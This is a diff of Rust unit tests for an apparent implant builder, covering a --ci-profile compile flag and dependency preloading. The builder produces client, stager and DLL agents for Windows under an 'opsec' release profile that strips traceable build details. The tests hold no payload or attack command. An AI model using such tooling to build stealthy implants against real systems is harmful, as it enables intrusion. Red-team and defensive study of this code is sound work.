+        // No --deps-preload-dir and no RCM_DEPOT_DIR in a scrubbed env.
+        let cli = cli_with(&["builder", "--deps-preload", "a@1.0.0"]);
+        // Env may or may not have RCM_DEPOT_DIR; only assert the failure
+        // when it is absent.
+        if std::env::var("RCM_DEPOT_DIR").is_err() {
+            assert!(build_dep_config(&cli).is_err());
+        }
+        // Flag form resolves against a real depot dir.
+        let dir = depot_with_entry("cli", "a", "1.0.0", &good_manifest("a", "1.0.0"));
+        let cli = cli_with(&[
+            "builder", "--deps-preload", "a@1.0.0",
+            "--deps-preload-dir", dir.to_str().unwrap(),
+        ]);
+        let cfg = build_dep_config(&cli).unwrap();
+        assert!(cfg.preload_json.is_some());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    // ── CI compile profile: --ci-profile ──────────────────────────────
+
+    /// Build the agent cargo command for tests with fixed plumbing so the
+    /// emitted arg vector is deterministic and snapshot-able.
+    fn ci_test_compile_cmd(cli: &Cli, bin_name: &str) -> Command {
+        let dep = build_dep_config(cli).expect("dep config");
+        agent_compile_command(
+            Path::new("cargo"),
+            Path::new("/proj"),
+            "x86_64-pc-windows-gnu",
+            Path::new("/proj/target"),
+            "{}",
+            "-Zlocation-detail=none -Zunstable-options -Cpanic=immediate-abort",
+            &["-Ztrim-paths".to_string(), "-Zbuild-std=std,panic_abort".to_string()],
+            bin_name,
+            cli,
+            &dep,
+            true,
+            "nightly",
+        )
+    }
+
+    /// True when `args` contains the adjacent pair [flag, value].
+    fn has_pair(args: &[String], flag: &str, value: &str) -> bool {
+        args.windows(2).any(|w| w[0] == flag && w[1] == value)
+    }
+
+    /// Collect a Command's args as owned Strings for snapshot comparison.
+    fn cmd_args(cmd: &Command) -> Vec<String> {
+        cmd.get_args()
+            .map(|a| a.to_string_lossy().into_owned())
+            .collect()
+    }
+
+    /// The exact default (release opsec profile) arg vector for a client
+    /// compile with the fixed plumbing above. --ci-profile must not alter
+    /// one element of this.
+    fn default_client_args() -> Vec<String> {
+        [
+            "build", "--release", "--target", "x86_64-pc-windows-gnu",
+            "--bin", "client", "--target-dir", "/proj/target",
+            "-Ztrim-paths", "-Zbuild-std=std,panic_abort",
+            "--no-default-features", "--features", "core,agent-quiet",
+        ]
+        .iter()
+        .map(|s| s.to_string())
+        .collect()
+    }
+
+    #[test]
+    fn ci_profile_flag_parses_and_defaults_off() {
+        // Default off: the release opsec profile is unchanged unless the
+        // operator asks for the CI profile.
+        let cli = cli_with(&["builder"]);
+        assert!(!cli.ci_profile);
+        let cli = cli_with(&["builder", "--ci-profile"]);
+        assert!(cli.ci_profile);
+    }
+
+    #[test]
+    fn ci_profile_forces_thin_lto_and_cgu16() {
+        let def = cmd_args(&ci_test_compile_cmd(&cli_with(&["builder"]), "client"));
+        let ci  = cmd_args(&ci_test_compile_cmd(&cli_with(&["builder", "--ci-profile"]), "client"));
+
+        // ci-profile overrides the [profile.release] LTO knobs through
+        // cargo --config pairs (NOT RUSTFLAGS: rustc hard-errors on a
+        // duplicate singleton -C option).
+        assert!(has_pair(&ci, "--config", r#"profile.release.lto="thin""#));
+        assert!(has_pair(&ci, "--config", "profile.release.codegen-units=16"));
+
+        // The ci vector is exactly the default vector plus those four
+        // elements - nothing else about the invocation changes.
+        let ci_without_overrides: Vec<String> = {
+            let mut out = Vec::new();
+            let mut it = ci.iter().peekable();
+            while let Some(a) = it.next() {
+                if a == "--config" {
+                    it.next(); // drop the --config value pair element
+                } else {
+                    out.push(a.clone());
+                }
+            }
+            out
+        };
+        assert_eq!(ci_without_overrides, def);
+        assert_eq!(ci.len(), def.len() + 4);
+    }
+
+    #[test]
+    fn ci_profile_default_args_unchanged_snapshot() {
+        // Snapshot: the default arg vector (before/after the flag exists)
+        // must be byte-identical - the release opsec profile is untouched.
+        let cli = cli_with(&["builder"]);
+        assert_eq!(cmd_args(&ci_test_compile_cmd(&cli, "client")), default_client_args());
+    }
+
+    #[test]
+    fn ci_profile_composes_with_platform_and_skeleton() {
+        // --ci-profile composes with --platform windows|linux|macos and the
+        // (deprecated, default-on) --skeleton: feature selection and the
+        // LTO overrides both land in the same invocation.
+        for platform in ["windows", "linux", "macos"] {
+            let cli = cli_with(&["builder", "--platform", platform, "--skeleton", "--ci-profile"]);
+            assert!(cli.ci_profile);
+            assert!(cli.skeleton);
+            let args = cmd_args(&ci_test_compile_cmd(&cli, "client"));
+            // Skeleton feature selection is intact...
+            assert!(has_pair(&args, "--features", "core,agent-quiet"));
+            assert!(args.iter().any(|a| a == "--no-default-features"));
+            // ...and the ci LTO overrides are present alongside it.
+            assert!(has_pair(&args, "--config", r#"profile.release.lto="thin""#));
+            assert!(has_pair(&args, "--config", "profile.release.codegen-units=16"));
+        }
+    }
+
+    #[test]
+    fn ci_profile_applies_to_dll_and_stager_compiles() {
+        // The profile rides through agent_compile_command, so it also
+        // covers the dll (-p client_dll) and staged-payload (stager -> client
+        // bin) compiles, which share the construction.
+        let cli = cli_with(&["builder", "--ci-profile"]);
+        for bin in ["client", "stager", "client_dll"] {
+            let args = cmd_args(&ci_test_compile_cmd(&cli, bin));
+            assert!(
+                has_pair(&args, "--config", r#"profile.release.lto="thin""#),
+                "ci LTO override missing for bin {bin}"
+            );
+            assert!(
+                has_pair(&args, "--config", "profile.release.codegen-units=16"),
+                "ci cgu override missing for bin {bin}"
+            );
+        }
     }
 }
